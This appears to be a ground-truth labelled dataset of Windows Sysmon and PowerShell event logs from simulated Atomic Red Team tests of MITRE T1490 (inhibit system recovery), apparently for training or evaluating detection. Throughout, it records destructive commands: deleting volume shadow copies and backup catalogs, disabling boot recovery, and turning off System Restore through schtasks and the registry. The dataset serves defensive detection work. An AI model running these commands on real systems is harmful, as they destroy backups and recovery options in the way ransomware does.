+host = DESKTOP-43B3OH1source = C:\Users\nus\Desktop\TTP_logs\15ttp_logs_2\T1197\T1197.evtxsourcetype = WinEventLog:Microsoft-Windows-Sysmon/Operational",27e4a5984e1816a867e8ae5f91cdf48055e97a9b5f3b325787edde9d3154af91,2024-09-02T23:05:27.8910056Z,C:\Users\Win11Pro\Documents\18_kdt_팀프로젝트_6차~1214\out_data\Simulated-Atomic-Test-with-Ground-Truth\ttp_logs\T1197\T1197.evtx,0.3658341,True
+T1490_malicious_logs(GT).txt:1,T1490,Atomic Test #1 - Windows - Delete Volume Shadow Copies,Log1,C:\Users\Win11Pro\Documents\18_kdt_팀프로젝트_6차~1214\out_data\Simulated-Atomic-Test-with-Ground-Truth\TTP_malicious_logs(Ground-Truth)\T1490_malicious_logs(GT).txt,491919,1,Microsoft-Windows-Sysmon/Operational,DESKTOP-43B3OH1,Microsoft-Windows-Sysmon,09/11/2024 07:25:06 AM,"Process Create:
+RuleName: -
+UtcTime: 2024-09-10 23:25:06.071
+ProcessGuid: {6f6dba56-d552-66e0-a6a5-3c0000001700}
+ProcessId: 141616
+Image: C:\Windows\System32\vssadmin.exe
+FileVersion: 10.0.19041.1 (WinBuild.160101.0800)
+Description: Command Line Interface for Microsoft® Volume Shadow Copy Service 
+Product: Microsoft® Windows® Operating System
+Company: Microsoft Corporation
+OriginalFileName: VSSADMIN.EXE
+CommandLine: ""C:\Windows\system32\vssadmin.exe"" delete shadows /all /quiet
+CurrentDirectory: E:\Experiment\Windows-Hacker-Attack-Program\caldera\T1053.005-Scheduled-Task\
+User: DESKTOP-43B3OH1\xcy
+LogonGuid: {6f6dba56-34a7-66d6-0a51-0c2102000000}
+LogonId: 0x2210C510A
+TerminalSessionId: 2
+IntegrityLevel: High
+Hashes: SHA1=AAFE91BDC580260E4EF7FABC6B273FF0AE1E703F,MD5=B58073DB8892B67A672906C9358020EC,SHA256=8C1FABCC2196E4D096B7D155837C5F699AD7F55EDBF84571E4F8E03500B7A8B0,IMPHASH=C1EDC431CD345F0A0F32019895D13FCE
+ParentProcessGuid: {6f6dba56-c92c-66d7-881d-2d0000001700}
+ParentProcessId: 10628
+ParentImage: C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe
+ParentCommandLine: ""C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe"" 
+ParentUser: DESKTOP-43B3OH1\xcy",13c4f3dd552e7b51068e9ca348c96835a31f4c1f9579634abfc4e824848f2be4,2024-09-10T23:25:06.0918765Z,C:\Users\Win11Pro\Documents\18_kdt_팀프로젝트_6차~1214\out_data\Simulated-Atomic-Test-with-Ground-Truth\ttp_logs\T1490\T1490.evtx,0.3658341,True
+T1490_malicious_logs(GT).txt:2,T1490,Atomic Test #1 - Windows - Delete Volume Shadow Copies,Log2,C:\Users\Win11Pro\Documents\18_kdt_팀프로젝트_6차~1214\out_data\Simulated-Atomic-Test-with-Ground-Truth\TTP_malicious_logs(Ground-Truth)\T1490_malicious_logs(GT).txt,490316,1,Microsoft-Windows-Sysmon/Operational,DESKTOP-43B3OH1,Microsoft-Windows-Sysmon,09/11/2024 07:24:48 AM,"Process Create:
+RuleName: -
+UtcTime: 2024-09-10 23:24:48.343
+ProcessGuid: {6f6dba56-d540-66e0-88a5-3c0000001700}
+ProcessId: 139624
+Image: C:\Windows\System32\vssadmin.exe
+FileVersion: 10.0.19041.1 (WinBuild.160101.0800)
+Description: Command Line Interface for Microsoft® Volume Shadow Copy Service 
+Product: Microsoft® Windows® Operating System
+Company: Microsoft Corporation
+OriginalFileName: VSSADMIN.EXE
+CommandLine: vssadmin.exe  delete shadows /all /quiet
+CurrentDirectory: C:\Windows\system32\
+User: DESKTOP-43B3OH1\xcy
+LogonGuid: {6f6dba56-34a7-66d6-0a51-0c2102000000}
+LogonId: 0x2210C510A
+TerminalSessionId: 2
+IntegrityLevel: High
+Hashes: SHA1=AAFE91BDC580260E4EF7FABC6B273FF0AE1E703F,MD5=B58073DB8892B67A672906C9358020EC,SHA256=8C1FABCC2196E4D096B7D155837C5F699AD7F55EDBF84571E4F8E03500B7A8B0,IMPHASH=C1EDC431CD345F0A0F32019895D13FCE
+ParentProcessGuid: {6f6dba56-c9eb-66d7-e61e-2d0000001700}
+ParentProcessId: 109704
+ParentImage: C:\Windows\System32\cmd.exe
+ParentCommandLine: cmd
+ParentUser: DESKTOP-43B3OH1\xcy",99cbd2a87e56aa77e41e2bdc86518bc176a14e529285c9dad36229bea511dd55,2024-09-10T23:24:48.3573788Z,C:\Users\Win11Pro\Documents\18_kdt_팀프로젝트_6차~1214\out_data\Simulated-Atomic-Test-with-Ground-Truth\ttp_logs\T1490\T1490.evtx,0.3658341,True
+T1490_malicious_logs(GT).txt:3,T1490,Atomic Test #1 - Windows - Delete Volume Shadow Copies,Log3,C:\Users\Win11Pro\Documents\18_kdt_팀프로젝트_6차~1214\out_data\Simulated-Atomic-Test-with-Ground-Truth\TTP_malicious_logs(Ground-Truth)\T1490_malicious_logs(GT).txt,486421,1,Microsoft-Windows-Sysmon/Operational,DESKTOP-43B3OH1,Microsoft-Windows-Sysmon,09/11/2024 07:24:16 AM,"Process Create:
+RuleName: -
+UtcTime: 2024-09-10 23:24:16.370
+ProcessGuid: {6f6dba56-d520-66e0-40a5-3c0000001700}
+ProcessId: 143856
+Image: C:\Windows\System32\vssadmin.exe
+FileVersion: 10.0.19041.1 (WinBuild.160101.0800)
+Description: Command Line Interface for Microsoft® Volume Shadow Copy Service 
+Product: Microsoft® Windows® Operating System
+Company: Microsoft Corporation
+OriginalFileName: VSSADMIN.EXE
+CommandLine: vssadmin.exe  delete shadows /all /quiet
+CurrentDirectory: C:\Windows\system32\
+User: DESKTOP-43B3OH1\xcy
+LogonGuid: {6f6dba56-34a7-66d6-0a51-0c2102000000}
+LogonId: 0x2210C510A
+TerminalSessionId: 2
+IntegrityLevel: High
+Hashes: SHA1=AAFE91BDC580260E4EF7FABC6B273FF0AE1E703F,MD5=B58073DB8892B67A672906C9358020EC,SHA256=8C1FABCC2196E4D096B7D155837C5F699AD7F55EDBF84571E4F8E03500B7A8B0,IMPHASH=C1EDC431CD345F0A0F32019895D13FCE
+ParentProcessGuid: {6f6dba56-c9eb-66d7-e61e-2d0000001700}
+ParentProcessId: 109704
+ParentImage: C:\Windows\System32\cmd.exe
+ParentCommandLine: cmd
+ParentUser: DESKTOP-43B3OH1\xcy",d5d2fc1c41764c686294f502ece903ab6e6e03b416c2a065e31a7b45dcb0323f,2024-09-10T23:24:16.3830050Z,C:\Users\Win11Pro\Documents\18_kdt_팀프로젝트_6차~1214\out_data\Simulated-Atomic-Test-with-Ground-Truth\ttp_logs\T1490\T1490.evtx,0.3658341,True
+T1490_malicious_logs(GT).txt:5,T1490,Atomic Test #2 - Windows - Delete Volume Shadow Copies via WMI,Log1,C:\Users\Win11Pro\Documents\18_kdt_팀프로젝트_6차~1214\out_data\Simulated-Atomic-Test-with-Ground-Truth\TTP_malicious_logs(Ground-Truth)\T1490_malicious_logs(GT).txt,495366,1,Microsoft-Windows-Sysmon/Operational,DESKTOP-43B3OH1,Microsoft-Windows-Sysmon,09/11/2024 07:25:40 AM,"Process Create:
+RuleName: -
+UtcTime: 2024-09-10 23:25:40.475
+ProcessGuid: {6f6dba56-d574-66e0-e5a5-3c0000001700}
+ProcessId: 136396
+Image: C:\Windows\System32\wbem\WMIC.exe
+FileVersion: 10.0.19041.4355 (WinBuild.160101.0800)
+Description: WMI Commandline Utility
+Product: Microsoft® Windows® Operating System
+Company: Microsoft Corporation
+OriginalFileName: wmic.exe
+CommandLine: wmic.exe  shadowcopy delete
+CurrentDirectory: C:\Windows\system32\
+User: DESKTOP-43B3OH1\xcy
+LogonGuid: {6f6dba56-34a7-66d6-0a51-0c2102000000}
+LogonId: 0x2210C510A
+TerminalSessionId: 2
+IntegrityLevel: High
+Hashes: SHA1=BC2AF7B06E6FA7CF10ACC2686EA7E491A28DFB6D,MD5=F04138FE0E6A4814BF3942E3037900F4,SHA256=BF4FA71C1495F95ADBCF3F7C7D41837E2661622C2EE3B24CD9647676047578DA,IMPHASH=527C7C66CDD13D72D793BCA3A417BCBE
+ParentProcessGuid: {6f6dba56-c9eb-66d7-e61e-2d0000001700}
+ParentProcessId: 109704
+ParentImage: C:\Windows\System32\cmd.exe
+ParentCommandLine: cmd
+ParentUser: DESKTOP-43B3OH1\xcy",25f5dff71a6ca36410f39e047b05b84c8ecd04c553b7d29df13ab17e51d07f46,2024-09-10T23:25:40.4873589Z,C:\Users\Win11Pro\Documents\18_kdt_팀프로젝트_6차~1214\out_data\Simulated-Atomic-Test-with-Ground-Truth\ttp_logs\T1490\T1490.evtx,0.3658341,True
+T1490_malicious_logs(GT).txt:7,T1490,Atomic Test #3 - Windows - wbadmin Delete Windows Backup Catalog,Log1,C:\Users\Win11Pro\Documents\18_kdt_팀프로젝트_6차~1214\out_data\Simulated-Atomic-Test-with-Ground-Truth\TTP_malicious_logs(Ground-Truth)\T1490_malicious_logs(GT).txt,497950,1,Microsoft-Windows-Sysmon/Operational,DESKTOP-43B3OH1,Microsoft-Windows-Sysmon,09/11/2024 07:26:05 AM,"Process Create:
+RuleName: -
+UtcTime: 2024-09-10 23:26:05.161
+ProcessGuid: {6f6dba56-d58d-66e0-15a6-3c0000001700}
+ProcessId: 139864
+Image: C:\Windows\System32\wbadmin.exe
+FileVersion: 10.0.19041.3636 (WinBuild.160101.0800)
+Description: Command Line Interface for Microsoft® BLB Backup
+Product: Microsoft® Windows® Operating System
+Company: Microsoft Corporation
+OriginalFileName: WBADMIN.EXE
+CommandLine: ""C:\Windows\system32\wbadmin.exe"" delete catalog -quiet
+CurrentDirectory: E:\Experiment\Windows-Hacker-Attack-Program\caldera\T1053.005-Scheduled-Task\
+User: DESKTOP-43B3OH1\xcy
+LogonGuid: {6f6dba56-34a7-66d6-0a51-0c2102000000}
+LogonId: 0x2210C510A
+TerminalSessionId: 2
+IntegrityLevel: High
+Hashes: SHA1=AFC20FEEDDD3DDD2349F3251EE03786BE280D051,MD5=151FEEFF52D82BFB150B80F852DC7B50,SHA256=94235BD6D75B2B11243F47D7EA2B5958433CCDE58368C2C9F1B14226E68867F6,IMPHASH=D72A8A096458529EDF54E67F5F212651
+ParentProcessGuid: {6f6dba56-c92c-66d7-881d-2d0000001700}
+ParentProcessId: 10628
+ParentImage: C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe
+ParentCommandLine: ""C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe"" 
+ParentUser: DESKTOP-43B3OH1\xcy",36ed65e1a09fdee9eebb553ef85f7310be7c7a2afc5e98e7696c80ab51818ab8,2024-09-10T23:26:05.1718496Z,C:\Users\Win11Pro\Documents\18_kdt_팀프로젝트_6차~1214\out_data\Simulated-Atomic-Test-with-Ground-Truth\ttp_logs\T1490\T1490.evtx,0.3658341,True
+T1490_malicious_logs(GT).txt:8,T1490,Atomic Test #3 - Windows - wbadmin Delete Windows Backup Catalog,Log2,C:\Users\Win11Pro\Documents\18_kdt_팀프로젝트_6차~1214\out_data\Simulated-Atomic-Test-with-Ground-Truth\TTP_malicious_logs(Ground-Truth)\T1490_malicious_logs(GT).txt,496626,1,Microsoft-Windows-Sysmon/Operational,DESKTOP-43B3OH1,Microsoft-Windows-Sysmon,09/11/2024 07:25:56 AM,"Process Create:
+RuleName: -
+UtcTime: 2024-09-10 23:25:56.416
+ProcessGuid: {6f6dba56-d584-66e0-fda5-3c0000001700}
+ProcessId: 141168
+Image: C:\Windows\System32\wbadmin.exe
+FileVersion: 10.0.19041.3636 (WinBuild.160101.0800)
+Description: Command Line Interface for Microsoft® BLB Backup
+Product: Microsoft® Windows® Operating System
+Company: Microsoft Corporation
+OriginalFileName: WBADMIN.EXE
+CommandLine: wbadmin  delete catalog -quiet
+CurrentDirectory: C:\Windows\system32\
+User: DESKTOP-43B3OH1\xcy
+LogonGuid: {6f6dba56-34a7-66d6-0a51-0c2102000000}
+LogonId: 0x2210C510A
+TerminalSessionId: 2
+IntegrityLevel: High
+Hashes: SHA1=AFC20FEEDDD3DDD2349F3251EE03786BE280D051,MD5=151FEEFF52D82BFB150B80F852DC7B50,SHA256=94235BD6D75B2B11243F47D7EA2B5958433CCDE58368C2C9F1B14226E68867F6,IMPHASH=D72A8A096458529EDF54E67F5F212651
+ParentProcessGuid: {6f6dba56-c9eb-66d7-e61e-2d0000001700}
+ParentProcessId: 109704
+ParentImage: C:\Windows\System32\cmd.exe
+ParentCommandLine: cmd
+ParentUser: DESKTOP-43B3OH1\xcy",9c7c645e2ac37f8ef3047fe68ca68870682e572b446d728e7661ddfeeff83ddd,2024-09-10T23:25:56.4337472Z,C:\Users\Win11Pro\Documents\18_kdt_팀프로젝트_6차~1214\out_data\Simulated-Atomic-Test-with-Ground-Truth\ttp_logs\T1490\T1490.evtx,0.3658341,True
+T1490_malicious_logs(GT).txt:10,T1490,Atomic Test #4 - Windows - Disable Windows Recovery Console Repair,Log1,C:\Users\Win11Pro\Documents\18_kdt_팀프로젝트_6차~1214\out_data\Simulated-Atomic-Test-with-Ground-Truth\TTP_malicious_logs(Ground-Truth)\T1490_malicious_logs(GT).txt,499466,1,Microsoft-Windows-Sysmon/Operational,DESKTOP-43B3OH1,Microsoft-Windows-Sysmon,09/11/2024 07:26:18 AM,"Process Create:
+RuleName: -
+UtcTime: 2024-09-10 23:26:18.488
+ProcessGuid: {6f6dba56-d59a-66e0-2ea6-3c0000001700}
+ProcessId: 143748
+Image: C:\Windows\System32\bcdedit.exe
+FileVersion: 10.0.19041.4648 (WinBuild.160101.0800)
+Description: Boot Configuration Data Editor
+Product: Microsoft® Windows® Operating System
+Company: Microsoft Corporation
+OriginalFileName: bcdedit.exe
+CommandLine: bcdedit.exe  /set {default} bootstatuspolicy ignoreallfailures
+CurrentDirectory: C:\Windows\system32\
+User: DESKTOP-43B3OH1\xcy
+LogonGuid: {6f6dba56-34a7-66d6-0a51-0c2102000000}
+LogonId: 0x2210C510A
+TerminalSessionId: 2
+IntegrityLevel: High
+Hashes: SHA1=22378A175CC9E35C0A2C856F329C4F9EC4219A0E,MD5=46AE614192BC719A3E54BB50404B0081,SHA256=9C7E4D8390A3674D711A10E23D4F4A6A816E0884342C505FB58DADE865A193D4,IMPHASH=ED47BFF4333B75903582989F6C229A64
+ParentProcessGuid: {6f6dba56-c9eb-66d7-e61e-2d0000001700}
+ParentProcessId: 109704
+ParentImage: C:\Windows\System32\cmd.exe
+ParentCommandLine: cmd
+ParentUser: DESKTOP-43B3OH1\xcy",37e01f2fc7f454c44ef0645a0b040aaffb42fc6335c8f09ed5e539eeb002fdf9,2024-09-10T23:26:18.5494125Z,C:\Users\Win11Pro\Documents\18_kdt_팀프로젝트_6차~1214\out_data\Simulated-Atomic-Test-with-Ground-Truth\ttp_logs\T1490\T1490.evtx,0.3658341,True
+T1490_malicious_logs(GT).txt:11,T1490,Atomic Test #4 - Windows - Disable Windows Recovery Console Repair,Log2,C:\Users\Win11Pro\Documents\18_kdt_팀프로젝트_6차~1214\out_data\Simulated-Atomic-Test-with-Ground-Truth\TTP_malicious_logs(Ground-Truth)\T1490_malicious_logs(GT).txt,499873,1,Microsoft-Windows-Sysmon/Operational,DESKTOP-43B3OH1,Microsoft-Windows-Sysmon,09/11/2024 07:26:20 AM,"Process Create:
+RuleName: -
+UtcTime: 2024-09-10 23:26:20.544
+ProcessGuid: {6f6dba56-d59c-66e0-35a6-3c0000001700}
+ProcessId: 138704
+Image: C:\Windows\System32\bcdedit.exe
+FileVersion: 10.0.19041.4648 (WinBuild.160101.0800)
+Description: Boot Configuration Data Editor
+Product: Microsoft® Windows® Operating System
+Company: Microsoft Corporation
+OriginalFileName: bcdedit.exe
+CommandLine: bcdedit.exe  /set {default} recoveryenabled no
+CurrentDirectory: C:\Windows\system32\
+User: DESKTOP-43B3OH1\xcy
+LogonGuid: {6f6dba56-34a7-66d6-0a51-0c2102000000}
+LogonId: 0x2210C510A
+TerminalSessionId: 2
+IntegrityLevel: High
+Hashes: SHA1=22378A175CC9E35C0A2C856F329C4F9EC4219A0E,MD5=46AE614192BC719A3E54BB50404B0081,SHA256=9C7E4D8390A3674D711A10E23D4F4A6A816E0884342C505FB58DADE865A193D4,IMPHASH=ED47BFF4333B75903582989F6C229A64
+ParentProcessGuid: {6f6dba56-c9eb-66d7-e61e-2d0000001700}
+ParentProcessId: 109704
+ParentImage: C:\Windows\System32\cmd.exe
+ParentCommandLine: cmd
+ParentUser: DESKTOP-43B3OH1\xcy",1768959e36b2cb84881473bf29eb79329b547810af4b5c00b2e5a1eee4dcede5,2024-09-10T23:26:20.5545508Z,C:\Users\Win11Pro\Documents\18_kdt_팀프로젝트_6차~1214\out_data\Simulated-Atomic-Test-with-Ground-Truth\ttp_logs\T1490\T1490.evtx,0.3658341,True
+T1490_malicious_logs(GT).txt:13,T1490,Atomic Test #5 - Windows - Delete Volume Shadow Copies via WMI with PowerShell,Log1,C:\Users\Win11Pro\Documents\18_kdt_팀프로젝트_6차~1214\out_data\Simulated-Atomic-Test-with-Ground-Truth\TTP_malicious_logs(Ground-Truth)\T1490_malicious_logs(GT).txt,6033,4104,Microsoft-Windows-PowerShell/Operational,DESKTOP-J7QIHDK,Microsoft-Windows-PowerShell,10/10/2024 03:35:11 PM,"正在创建 Scriptblock 文本(已完成 1，共 1):
+Get-WmiObject Win32_Shadowcopy | ForEach-Object {$_.Delete();}
+
+ScriptBlock ID: 58273d85-7d6e-4423-9d34-c005863356ab",5f713bb10d2796c7b900e347eec9f2d20500af958a18841ffa3cfe04a53be57c,2024-10-10T07:35:11.9910233Z,C:\Users\Win11Pro\Documents\18_kdt_팀프로젝트_6차~1214\out_data\Simulated-Atomic-Test-with-Ground-Truth\ttp_logs\T1490\T1490_powershell.evtx,0.3658341,True
+T1490_malicious_logs(GT).txt:15,T1490,Atomic Test #7 - Windows - wbadmin Delete systemstatebackup,Log1,C:\Users\Win11Pro\Documents\18_kdt_팀프로젝트_6차~1214\out_data\Simulated-Atomic-Test-with-Ground-Truth\TTP_malicious_logs(Ground-Truth)\T1490_malicious_logs(GT).txt,508853,1,Microsoft-Windows-Sysmon/Operational,DESKTOP-43B3OH1,Microsoft-Windows-Sysmon,09/11/2024 07:27:56 AM,"Process Create:
+RuleName: -
+UtcTime: 2024-09-10 23:27:56.125
+ProcessGuid: {6f6dba56-d5fc-66e0-daa6-3c0000001700}
+ProcessId: 143640
+Image: C:\Windows\System32\wbadmin.exe
+FileVersion: 10.0.19041.3636 (WinBuild.160101.0800)
+Description: Command Line Interface for Microsoft® BLB Backup
+Product: Microsoft® Windows® Operating System
+Company: Microsoft Corporation
+OriginalFileName: WBADMIN.EXE
+CommandLine: ""C:\Windows\system32\wbadmin.exe"" delete systemstatebackup -keepVersions:0
+CurrentDirectory: E:\Experiment\Windows-Hacker-Attack-Program\caldera\T1053.005-Scheduled-Task\
+User: DESKTOP-43B3OH1\xcy
+LogonGuid: {6f6dba56-34a7-66d6-0a51-0c2102000000}
+LogonId: 0x2210C510A
+TerminalSessionId: 2
+IntegrityLevel: High
+Hashes: SHA1=AFC20FEEDDD3DDD2349F3251EE03786BE280D051,MD5=151FEEFF52D82BFB150B80F852DC7B50,SHA256=94235BD6D75B2B11243F47D7EA2B5958433CCDE58368C2C9F1B14226E68867F6,IMPHASH=D72A8A096458529EDF54E67F5F212651
+ParentProcessGuid: {6f6dba56-c92c-66d7-881d-2d0000001700}
+ParentProcessId: 10628
+ParentImage: C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe
+ParentCommandLine: ""C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe"" 
+ParentUser: DESKTOP-43B3OH1\xcy",4cdfba5ba5c6a2b439671851edd8a929ec45ba41b3c71e07a5fc82ae78e56996,2024-09-10T23:27:56.1320111Z,C:\Users\Win11Pro\Documents\18_kdt_팀프로젝트_6차~1214\out_data\Simulated-Atomic-Test-with-Ground-Truth\ttp_logs\T1490\T1490.evtx,0.3658341,True
+T1490_malicious_logs(GT).txt:16,T1490,Atomic Test #7 - Windows - wbadmin Delete systemstatebackup,Log2,C:\Users\Win11Pro\Documents\18_kdt_팀프로젝트_6차~1214\out_data\Simulated-Atomic-Test-with-Ground-Truth\TTP_malicious_logs(Ground-Truth)\T1490_malicious_logs(GT).txt,507523,1,Microsoft-Windows-Sysmon/Operational,DESKTOP-43B3OH1,Microsoft-Windows-Sysmon,09/11/2024 07:27:41 AM,"Process Create:
+RuleName: -
+UtcTime: 2024-09-10 23:27:41.190
+ProcessGuid: {6f6dba56-d5ed-66e0-c0a6-3c0000001700}
+ProcessId: 143304
+Image: C:\Windows\System32\wbadmin.exe
+FileVersion: 10.0.19041.3636 (WinBuild.160101.0800)
+Description: Command Line Interface for Microsoft® BLB Backup
+Product: Microsoft® Windows® Operating System
+Company: Microsoft Corporation
+OriginalFileName: WBADMIN.EXE
+CommandLine: wbadmin  delete systemstatebackup -keepVersions:0
+CurrentDirectory: C:\Windows\system32\
+User: DESKTOP-43B3OH1\xcy
+LogonGuid: {6f6dba56-34a7-66d6-0a51-0c2102000000}
+LogonId: 0x2210C510A
+TerminalSessionId: 2
+IntegrityLevel: High
+Hashes: SHA1=AFC20FEEDDD3DDD2349F3251EE03786BE280D051,MD5=151FEEFF52D82BFB150B80F852DC7B50,SHA256=94235BD6D75B2B11243F47D7EA2B5958433CCDE58368C2C9F1B14226E68867F6,IMPHASH=D72A8A096458529EDF54E67F5F212651
+ParentProcessGuid: {6f6dba56-c9eb-66d7-e61e-2d0000001700}
+ParentProcessId: 109704
+ParentImage: C:\Windows\System32\cmd.exe
+ParentCommandLine: cmd
+ParentUser: DESKTOP-43B3OH1\xcy",98d9ea97553112ab702cf892ed17183e57877c55e8989c7baefad67a8be35b42,2024-09-10T23:27:41.1991064Z,C:\Users\Win11Pro\Documents\18_kdt_팀프로젝트_6차~1214\out_data\Simulated-Atomic-Test-with-Ground-Truth\ttp_logs\T1490\T1490.evtx,0.3658341,True
+T1490_malicious_logs(GT).txt:18,T1490,Atomic Test #8 - Windows - Disable the SR scheduled task,Log1,C:\Users\Win11Pro\Documents\18_kdt_팀프로젝트_6차~1214\out_data\Simulated-Atomic-Test-with-Ground-Truth\TTP_malicious_logs(Ground-Truth)\T1490_malicious_logs(GT).txt,510447,1,Microsoft-Windows-Sysmon/Operational,DESKTOP-43B3OH1,Microsoft-Windows-Sysmon,09/11/2024 07:28:10 AM,"Process Create:
+RuleName: -
+UtcTime: 2024-09-10 23:28:10.342
+ProcessGuid: {6f6dba56-d60a-66e0-f6a6-3c0000001700}
+ProcessId: 141552
+Image: C:\Windows\System32\schtasks.exe
+FileVersion: 10.0.19041.3636 (WinBuild.160101.0800)
+Description: Task Scheduler Configuration Tool
+Product: Microsoft® Windows® Operating System
+Company: Microsoft Corporation
+OriginalFileName: schtasks.exe
+CommandLine: schtasks.exe  /Change /TN ""\Microsoft\Windows\SystemRestore\SR"" /disable
+CurrentDirectory: C:\Windows\system32\
+User: DESKTOP-43B3OH1\xcy
+LogonGuid: {6f6dba56-34a7-66d6-0a51-0c2102000000}
+LogonId: 0x2210C510A
+TerminalSessionId: 2
+IntegrityLevel: High",369e260d9af1ef08858ea74a29ee66102987f10d52bf7e8dc9667539a777cf9b,2024-09-10T23:28:10.3510917Z,C:\Users\Win11Pro\Documents\18_kdt_팀프로젝트_6차~1214\out_data\Simulated-Atomic-Test-with-Ground-Truth\ttp_logs\T1490\T1490.evtx,0.3658341,True
+T1490_malicious_logs(GT).txt:20,T1490,Atomic Test #9 - Disable System Restore Through Registry,Log1,C:\Users\Win11Pro\Documents\18_kdt_팀프로젝트_6차~1214\out_data\Simulated-Atomic-Test-with-Ground-Truth\TTP_malicious_logs(Ground-Truth)\T1490_malicious_logs(GT).txt,513383,1,Microsoft-Windows-Sysmon/Operational,DESKTOP-43B3OH1,Microsoft-Windows-Sysmon,09/11/2024 07:28:35 AM,"Process Create:
+RuleName: -
+UtcTime: 2024-09-10 23:28:35.732
+ProcessGuid: {6f6dba56-d623-66e0-2fa7-3c0000001700}
+ProcessId: 131620
+Image: C:\Windows\System32\reg.exe
+FileVersion: 10.0.19041.1 (WinBuild.160101.0800)
+Description: Registry Console Tool
+Product: Microsoft® Windows® Operating System
+Company: Microsoft Corporation
+OriginalFileName: reg.exe
+CommandLine: reg  add ""HKLM\SOFTWARE\Microsoft\Windows NT\CurrentVersion\SystemRestore"" /v ""DisableSR"" /t ""REG_DWORD"" /d ""1"" /f
+CurrentDirectory: C:\Windows\system32\
+User: DESKTOP-43B3OH1\xcy
+LogonGuid: {6f6dba56-34a7-66d6-0a51-0c2102000000}
+LogonId: 0x2210C510A
+TerminalSessionId: 2
+IntegrityLevel: High
+Hashes: SHA1=C0DB341DEFA8EF40C03ED769A9001D600E0F4DAE,MD5=227F63E1D9008B36BDBCC4B397780BE4,SHA256=C0E25B1F9B22DE445298C1E96DDFCEAD265CA030FA6626F61A4A4786CC4A3B7D,IMPHASH=BE482BE427FE212CFEF2CDA0E61F19AC
+ParentProcessGuid: {6f6dba56-c9eb-66d7-e61e-2d0000001700}
+ParentProcessId: 109704
+ParentImage: C:\Windows\System32\cmd.exe
+ParentCommandLine: cmd
+ParentUser: DESKTOP-43B3OH1\xcy",308d6e28f9382880633a9be73049f992a391d16b95c559fdc9bd51426f34d1e0,2024-09-10T23:28:35.7401309Z,C:\Users\Win11Pro\Documents\18_kdt_팀프로젝트_6차~1214\out_data\Simulated-Atomic-Test-with-Ground-Truth\ttp_logs\T1490\T1490.evtx,0.63247854,True
+T1490_malicious_logs(GT).txt:21,T1490,Atomic Test #9 - Disable System Restore Through Registry,Log2,C:\Users\Win11Pro\Documents\18_kdt_팀프로젝트_6차~1214\out_data\Simulated-Atomic-Test-with-Ground-Truth\TTP_malicious_logs(Ground-Truth)\T1490_malicious_logs(GT).txt,513259,1,Microsoft-Windows-Sysmon/Operational,DESKTOP-43B3OH1,Microsoft-Windows-Sysmon,09/11/2024 07:28:33 AM,"Process Create:
+RuleName: -
+UtcTime: 2024-09-10 23:28:33.782
+ProcessGuid: {6f6dba56-d621-66e0-2ba7-3c0000001700}
+ProcessId: 142712
+Image: C:\Windows\System32\reg.exe
+FileVersion: 10.0.19041.1 (WinBuild.160101.0800)
+Description: Registry Console Tool
+Product: Microsoft® Windows® Operating System
+Company: Microsoft Corporation
+OriginalFileName: reg.exe
+CommandLine: reg  add ""HKLM\SOFTWARE\Microsoft\Windows NT\CurrentVersion\SystemRestore"" /v ""DisableConfig"" /t ""REG_DWORD"" /d ""1"" /f
+CurrentDirectory: C:\Windows\system32\
+User: DESKTOP-43B3OH1\xcy
+LogonGuid: {6f6dba56-34a7-66d6-0a51-0c2102000000}
+LogonId: 0x2210C510A
+TerminalSessionId: 2
+IntegrityLevel: High
+Hashes: SHA1=C0DB341DEFA8EF40C03ED769A9001D600E0F4DAE,MD5=227F63E1D9008B36BDBCC4B397780BE4,SHA256=C0E25B1F9B22DE445298C1E96DDFCEAD265CA030FA6626F61A4A4786CC4A3B7D,IMPHASH=BE482BE427FE212CFEF2CDA0E61F19AC
+ParentProcessGuid: {6f6dba56-c9eb-66d7-e61e-2d0000001700}
+ParentProcessId: 109704
+ParentImage: C:\Windows\System32\cmd.exe
+ParentCommandLine: cmd
+ParentUser: DESKTOP-43B3OH1\xcy",93de6cba694cb823aa9be66cd95a52de8d1f1449a1797c36994498921e168f85,2024-09-10T23:28:33.7916669Z,C:\Users\Win11Pro\Documents\18_kdt_팀프로젝트_6차~1214\out_data\Simulated-Atomic-Test-with-Ground-Truth\ttp_logs\T1490\T1490.evtx,0.45260948,True
+T1490_malicious_logs(GT).txt:22,T1490,Atomic Test #9 - Disable System Restore Through Registry,Log3,C:\Users\Win11Pro\Documents\18_kdt_팀프로젝트_6차~1214\out_data\Simulated-Atomic-Test-with-Ground-Truth\TTP_malicious_logs(Ground-Truth)\T1490_malicious_logs(GT).txt,513237,1,Microsoft-Windows-Sysmon/Operational,DESKTOP-43B3OH1,Microsoft-Windows-Sysmon,09/11/2024 07:28:33 AM,"Process Create:
+RuleName: -
+UtcTime: 2024-09-10 23:28:33.756
+ProcessGuid: {6f6dba56-d621-66e0-2aa7-3c0000001700}
+ProcessId: 141616
+Image: C:\Windows\System32\reg.exe
+FileVersion: 10.0.19041.1 (WinBuild.160101.0800)
+Description: Registry Console Tool
+Product: Microsoft® Windows® Operating System
+Company: Microsoft Corporation
+OriginalFileName: reg.exe
+CommandLine: reg  add ""HKLM\SOFTWARE\Policies\Microsoft\Windows NT\SystemRestore"" /v ""DisableSR"" /t ""REG_DWORD"" /d ""1"" /f
+CurrentDirectory: C:\Windows\system32\
+User: DESKTOP-43B3OH1\xcy
+LogonGuid: {6f6dba56-34a7-66d6-0a51-0c2102000000}
+LogonId: 0x2210C510A
+TerminalSessionId: 2
+IntegrityLevel: High
+Hashes: SHA1=C0DB341DEFA8EF40C03ED769A9001D600E0F4DAE,MD5=227F63E1D9008B36BDBCC4B397780BE4,SHA256=C0E25B1F9B22DE445298C1E96DDFCEAD265CA030FA6626F61A4A4786CC4A3B7D,IMPHASH=BE482BE427FE212CFEF2CDA0E61F19AC
+ParentProcessGuid: {6f6dba56-c9eb-66d7-e61e-2d0000001700}
+ParentProcessId: 109704
+ParentImage: C:\Windows\System32\cmd.exe
+ParentCommandLine: cmd
